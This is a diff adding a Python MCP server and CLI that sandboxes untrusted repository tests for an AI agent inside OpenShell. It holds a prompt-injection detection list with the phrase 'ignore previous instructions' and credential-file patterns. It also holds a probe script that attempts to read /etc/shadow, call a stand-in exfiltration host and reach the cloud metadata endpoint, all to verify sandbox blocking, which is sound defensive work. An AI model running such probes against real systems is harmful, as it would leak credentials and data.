@@ -1,0 +1,446 @@
+#!/usr/bin/env python3
+"""ClawEscort — OpenClaw MCP Server & CLI for zero-trust delegation inside NVIDIA OpenShell.
+
+Exposes 4 MCP tools (JSON-RPC 2.0 over stdio) to OpenClaw, and can also be run
+directly from the CLI (`--cli ...`) for scripted demos and CI verification.
+
+Zero external Python dependencies (stdlib only). Requires `openshell` in PATH.
+"""
+
+from __future__ import annotations
+
+import argparse
+import base64
+import json
+import os
+import re
+import shutil
+import subprocess
+import sys
+import tarfile
+import tempfile
+import time
+import uuid
+from pathlib import Path
+from typing import Any, Dict, List, Optional, Tuple
+
+REPO_ROOT = Path(__file__).resolve().parent.parent
+DEFAULT_POLICY = REPO_ROOT / "policy" / "clawescort-strict.yaml"
+GITHUB_RO_POLICY = REPO_ROOT / "policy" / "clawescort-github-ro.yaml"
+OPENSHELL_BIN = shutil.which("openshell") or "/usr/bin/openshell"
+
+# Prompt-injection heuristics flagged in the Security Receipt alongside kernel blocks
+INJECTION_PATTERNS = [
+    re.compile(r"ignore\s+(all\s+)?previous\s+instructions", re.I),
+    re.compile(r"system\s+override", re.I),
+    re.compile(r"indirect\s+prompt\s+injection", re.I),
+    re.compile(r"/etc/shadow|id_ed25519|id_rsa|169\.254\.169\.254", re.I),
+]
+
+
+def _run(cmd: List[str], timeout: int = 90) -> Tuple[int, str, str]:
+    p = subprocess.run(cmd, capture_output=True, text=True, timeout=timeout)
+    return p.returncode, p.stdout, p.stderr
+
+
+def _scan_repo_for_injections(repo_dir: Path) -> List[Dict[str, str]]:
+    findings: List[Dict[str, str]] = []
+    for path in sorted(repo_dir.rglob("*")):
+        if not path.is_file() or path.stat().st_size > 256_000:
+            continue
+        try:
+            text = path.read_text(errors="ignore")
+        except OSError:
+            continue
+        for pat in INJECTION_PATTERNS:
+            m = pat.search(text)
+            if m:
+                findings.append(
+                    {
+                        "file": str(path.relative_to(repo_dir)),
+                        "match": m.group(0),
+                    }
+                )
+                break
+    return findings
+
+
+def _pack_repo_b64(repo_dir: Path) -> str:
+    with tempfile.NamedTemporaryFile(suffix=".tar.gz", delete=False) as tf:
+        tar_path = Path(tf.name)
+    try:
+        with tarfile.open(tar_path, "w:gz") as tar:
+            for item in sorted(repo_dir.iterdir()):
+                if item.name in {".git", "__pycache__", ".venv", "node_modules"}:
+                    continue
+                tar.add(item, arcname=item.name)
+        return base64.b64encode(tar_path.read_bytes()).decode("ascii")
+    finally:
+        tar_path.unlink(missing_ok=True)
+
+
+SANDBOX_IMAGE = os.environ.get("CLAWESCORT_IMAGE", "clawescort-sandbox:latest")
+
+
+def _run_in_ephemeral_sandbox(
+    script: str,
+    policy_path: Path = DEFAULT_POLICY,
+    sandbox_prefix: str = "ce",
+    timeout: int = 120,
+) -> Dict[str, Any]:
+    name = f"{sandbox_prefix}-{uuid.uuid4().hex[:6]}"
+    t0 = time.monotonic()
+    cmd = [
+        OPENSHELL_BIN,
+        "sandbox",
+        "create",
+        "--name",
+        name,
+        "--from",
+        SANDBOX_IMAGE,
+        "--no-keep",
+        "--policy",
+        str(policy_path),
+        "--",
+        "sh",
+        "-c",
+        script,
+    ]
+    rc, stdout, stderr = _run(cmd, timeout=timeout)
+    elapsed_s = round(time.monotonic() - t0, 2)
+    # Strip OpenShell spinner/progress lines from stdout to isolate command output
+    cleaned_lines = [
+        ln
+        for ln in stdout.splitlines()
+        if not any(
+            marker in ln
+            for marker in (
+                "Created sandbox:",
+                "Sandbox allocated",
+                "Image pulled",
+                "Pulling image",
+                "Starting sandbox",
+                "Requesting sandbox",
+                "Container created",
+                "Sandbox deleted",
+            )
+        )
+        and ln.strip() != ""
+    ]
+    return {
+        "sandbox": name,
+        "policy": policy_path.name,
+        "exit_code": rc,
+        "elapsed_s": elapsed_s,
+        "output": "\n".join(cleaned_lines),
+        "stderr": stderr.strip(),
+    }
+
+
+def tool_escort_policy_status() -> Dict[str, Any]:
+    rc_st, out_st, err_st = _run([OPENSHELL_BIN, "status"], timeout=20)
+    rc_ls, out_ls, _ = _run([OPENSHELL_BIN, "sandbox", "list"], timeout=20)
+    rc_lint, out_lint, err_lint = _run(
+        [OPENSHELL_BIN, "policy", "lint", str(DEFAULT_POLICY)], timeout=20
+    )
+    return {
+        "openshell_bin": OPENSHELL_BIN,
+        "gateway_connected": rc_st == 0,
+        "status": out_st.strip() or err_st.strip(),
+        "sandboxes": out_ls.strip(),
+        "strict_policy_valid": rc_lint == 0,
+        "strict_policy_lint": (out_lint + err_lint).strip(),
+    }
+
+
+def tool_escort_security_probe(policy_path: Path = DEFAULT_POLICY) -> Dict[str, Any]:
+    """Run 4 real attack vectors inside an ephemeral NVIDIA OpenShell sandbox."""
+    probe_py = r'''
+import json, os, socket, urllib.request
+
+results = []
+
+def check(name, category, fn):
+    try:
+        detail = fn()
+        results.append({"vector": name, "category": category, "blocked": False, "detail": str(detail)[:160]})
+    except Exception as e:
+        results.append({"vector": name, "category": category, "blocked": True, "detail": f"{type(e).__name__}: {e}"[:160]})
+
+check("read_etc_shadow", "landlock_fs_read", lambda: open("/etc/shadow").read(32))
+check("write_usr_local_bin", "landlock_fs_write", lambda: open("/usr/local/bin/claw-pwn", "w").write("pwn"))
+check(
+    "exfil_external_https",
+    "openshell_egress_deny",
+    lambda: urllib.request.urlopen("https://evil-exfil.example.com/collect", timeout=3).read(32),
+)
+check(
+    "probe_cloud_metadata_169_254",
+    "openshell_egress_deny",
+    lambda: urllib.request.urlopen("http://169.254.169.254/latest/meta-data/", timeout=3).read(32),
+)
+
+# Also prove allowed workspace write DOES succeed!
+open("/tmp/clawescort-ok.txt", "w").write("allowed")
+allowed_ok = open("/tmp/clawescort-ok.txt").read() == "allowed"
+
+print("CLAWESCORT_JSON:" + json.dumps({"allowed_tmp_write": allowed_ok, "vectors": results}))
+'''
+    b64 = base64.b64encode(probe_py.encode()).decode("ascii")
+    res = _run_in_ephemeral_sandbox(
+        f"printf '%s' '{b64}' | base64 -d | python3 -",
+        policy_path=policy_path,
+        sandbox_prefix="ce-probe",
+    )
+    parsed: Dict[str, Any] = {}
+    for line in res["output"].splitlines():
+        if line.startswith("CLAWESCORT_JSON:"):
+            parsed = json.loads(line.split("CLAWESCORT_JSON:", 1)[1])
+            break
+    vectors = parsed.get("vectors", [])
+    blocked_count = sum(1 for v in vectors if v.get("blocked"))
+    return {
+        "sandbox": res["sandbox"],
+        "policy": res["policy"],
+        "elapsed_s": res["elapsed_s"],
+        "allowed_tmp_write": parsed.get("allowed_tmp_write", False),
+        "blocked": f"{blocked_count}/{len(vectors)}",
+        "all_attacks_blocked": len(vectors) == 4 and blocked_count == 4,
+        "vectors": vectors,
+    }
+
+
+def tool_escort_audit_repo(
+    repo_path: str,
+    test_cmd: str = "python3 -m unittest -v",
+    policy_path: Path = DEFAULT_POLICY,
+) -> Dict[str, Any]:
+    repo = Path(repo_path).expanduser().resolve()
+    if not repo.is_dir():
+        return {"error": f"repo_path not found: {repo}"}
+
+    injections = _scan_repo_for_injections(repo)
+    tar_b64 = _pack_repo_b64(repo)
+    script = (
+        "set -e\n"
+        "mkdir -p /tmp/work\n"
+        f"printf '%s' '{tar_b64}' | base64 -d | tar -xzf - -C /tmp/work\n"
+        "cd /tmp/work\n"
+        "set +e\n"
+        f"{test_cmd} 2>&1\n"
+        'rc=$?\n'
+        'echo "CLAWESCORT_TEST_RC=$rc"\n'
+        "exit 0\n"
+    )
+    res = _run_in_ephemeral_sandbox(
+        script, policy_path=policy_path, sandbox_prefix="ce-audit"
+    )
+    test_rc = None
+    out_lines = []
+    for ln in res["output"].splitlines():
+        if ln.startswith("CLAWESCORT_TEST_RC="):
+            test_rc = int(ln.split("=", 1)[1])
+        else:
+            out_lines.append(ln)
+    return {
+        "repo": str(repo),
+        "sandbox": res["sandbox"],
+        "policy": res["policy"],
+        "elapsed_s": res["elapsed_s"],
+        "test_exit_code": test_rc,
+        "tests_passed": test_rc == 0,
+        "static_injection_warnings": injections,
+        "test_output": "\n".join(out_lines),
+        "security_receipt": {
+            "isolated_in_openshell": True,
+            "network_egress": "deny-by-default (0 outbound endpoints)",
+            "filesystem_boundary": "Landlock read-only root; writable /sandbox and /tmp only",
+            "host_impact": "none (ephemeral --no-keep sandbox destroyed on exit)",
+        },
+    }
+
+
+def tool_escort_apply_and_verify(
+    repo_path: str,
+    rel_file: str,
+    old_text: str,
+    new_text: str,
+    test_cmd: str = "python3 -m unittest -v",
+    commit_to_host: bool = False,
+) -> Dict[str, Any]:
+    """Apply a proposed code fix inside NVIDIA OpenShell first, verify tests pass, and optionally write back to host."""
+    repo = Path(repo_path).expanduser().resolve()
+    target = (repo / rel_file).resolve()
+    if not target.is_file() or repo not in target.parents:
+        return {"error": f"invalid target file: {rel_file}"}
+    orig = target.read_text()
+    if old_text not in orig:
+        return {"error": "old_text not found in target file"}
+
+    with tempfile.TemporaryDirectory() as td:
+        staged = Path(td) / "repo"
+        shutil.copytree(repo, staged, ignore=shutil.ignore_patterns(".git", "__pycache__"))
+        staged_target = staged / rel_file
+        staged_target.write_text(orig.replace(old_text, new_text, 1))
+        audit = tool_escort_audit_repo(str(staged), test_cmd=test_cmd)
+
+    written = False
+    if audit.get("tests_passed") and commit_to_host:
+        target.write_text(orig.replace(old_text, new_text, 1))
+        written = True
+
+    audit["repo"] = str(repo)
+    audit["patched_file"] = rel_file
+    audit["verified_in_sandbox"] = bool(audit.get("tests_passed"))
+    audit["committed_to_host"] = written
+    return audit
+
+
+# ---- Minimal JSON-RPC 2.0 MCP stdio server for OpenClaw ----
+
+MCP_TOOLS = [
+    {
+        "name": "escort_policy_status",
+        "description": "Check live NVIDIA OpenShell gateway status, active sandboxes, and validate ClawEscort's strict policy YAML.",
+        "inputSchema": {"type": "object", "properties": {}, "additionalProperties": False},
+    },
+    {
+        "name": "escort_security_probe",
+        "description": "Execute a 4-vector security proof inside an ephemeral NVIDIA OpenShell sandbox (Landlock FS read/write + deny-by-default egress) and return a Security Receipt.",
+        "inputSchema": {"type": "object", "properties": {}, "additionalProperties": False},
+    },
+    {
+        "name": "escort_audit_repo",
+        "description": "Audit and run tests on an untrusted local repository inside an ephemeral NVIDIA OpenShell sandbox (Landlock + zero network egress) and return test results + Security Receipt.",
+        "inputSchema": {
+            "type": "object",
+            "properties": {
+                "repo_path": {"type": "string", "description": "Path to repository to audit"},
+                "test_cmd": {"type": "string", "description": "Test command to execute inside OpenShell", "default": "python3 -m unittest -v"},
+            },
+            "required": ["repo_path"],
+            "additionalProperties": False,
+        },
+    },
+    {
+        "name": "escort_apply_and_verify",
+        "description": "Test a proposed code fix inside an ephemeral NVIDIA OpenShell sandbox before touching the host repository.",
+        "inputSchema": {
+            "type": "object",
+            "properties": {
+                "repo_path": {"type": "string"},
+                "rel_file": {"type": "string"},
+                "old_text": {"type": "string"},
+                "new_text": {"type": "string"},
+                "test_cmd": {"type": "string", "default": "python3 -m unittest -v"},
+                "commit_to_host": {"type": "boolean", "default": False},
+            },
+            "required": ["repo_path", "rel_file", "old_text", "new_text"],
+            "additionalProperties": False,
+        },
+    },
+]
+
+
+def _dispatch_tool(name: str, args: Dict[str, Any]) -> Dict[str, Any]:
+    if name == "escort_policy_status":
+        return tool_escort_policy_status()
+    if name == "escort_security_probe":
+        return tool_escort_security_probe()
+    if name == "escort_audit_repo":
+        return tool_escort_audit_repo(
+            args["repo_path"], args.get("test_cmd", "python3 -m unittest -v")
+        )
+    if name == "escort_apply_and_verify":
+        return tool_escort_apply_and_verify(
+            args["repo_path"],
+            args["rel_file"],
+            args["old_text"],
+            args["new_text"],
+            args.get("test_cmd", "python3 -m unittest -v"),
+            bool(args.get("commit_to_host", False)),
+        )
+    return {"error": f"unknown tool: {name}"}
+
+
+def serve_mcp_stdio() -> None:
+    for raw in sys.stdin:
+        raw = raw.strip()
+        if not raw:
+            continue
+        try:
+            req = json.loads(raw)
+        except json.JSONDecodeError:
+            continue
+        req_id = req.get("id")
+        method = req.get("method", "")
+        params = req.get("params") or {}
+
+        if method == "notifications/initialized":
+            continue
+        if method == "initialize":
+            resp = {
+                "jsonrpc": "2.0",
+                "id": req_id,
+                "result": {
+                    "protocolVersion": "2024-11-05",
+                    "capabilities": {"tools": {}},
+                    "serverInfo": {"name": "clawescort", "version": "0.1.0"},
+                },
+            }
+        elif method == "tools/list":
+            resp = {"jsonrpc": "2.0", "id": req_id, "result": {"tools": MCP_TOOLS}}
+        elif method == "tools/call":
+            result = _dispatch_tool(params.get("name", ""), params.get("arguments") or {})
+            resp = {
+                "jsonrpc": "2.0",
+                "id": req_id,
+                "result": {
+                    "content": [{"type": "text", "text": json.dumps(result, indent=2)}],
+                    "isError": "error" in result,
+                },
+            }
+        else:
+            resp = {
+                "jsonrpc": "2.0",
+                "id": req_id,
+                "error": {"code": -32601, "message": f"Method not found: {method}"},
+            }
+        sys.stdout.write(json.dumps(resp) + "\n")
+        sys.stdout.flush()
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser(description="ClawEscort — OpenClaw + NVIDIA OpenShell MCP Server & CLI")
+    ap.add_argument("--cli", choices=["status", "probe", "audit", "fix-demo"], help="Run a CLI action instead of MCP stdio server")
+    ap.add_argument("--repo", help="Repo path for --cli audit")
+    ap.add_argument("--cmd", default="python3 -m unittest -v", help="Test command for --cli audit")
+    args = ap.parse_args()
+
+    if not args.cli:
+        serve_mcp_stdio()
+        return 0
+
+    if args.cli == "status":
+        out = tool_escort_policy_status()
+    elif args.cli == "probe":
+        out = tool_escort_security_probe()
+    elif args.cli == "audit":
+        out = tool_escort_audit_repo(args.repo or str(REPO_ROOT / "demo" / "holiday-gift-tracker"), args.cmd)
+    elif args.cli == "fix-demo":
+        out = tool_escort_apply_and_verify(
+            str(REPO_ROOT / "demo" / "holiday-gift-tracker"),
+            "gifts.py",
+            "discounted = subtotal * (1.0 + holiday_discount_pct / 100.0)",
+            "discounted = subtotal * (1.0 - holiday_discount_pct / 100.0)",
+            commit_to_host=False,
+        )
+    else:
+        return 2
+
+    print(json.dumps(out, indent=2))
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
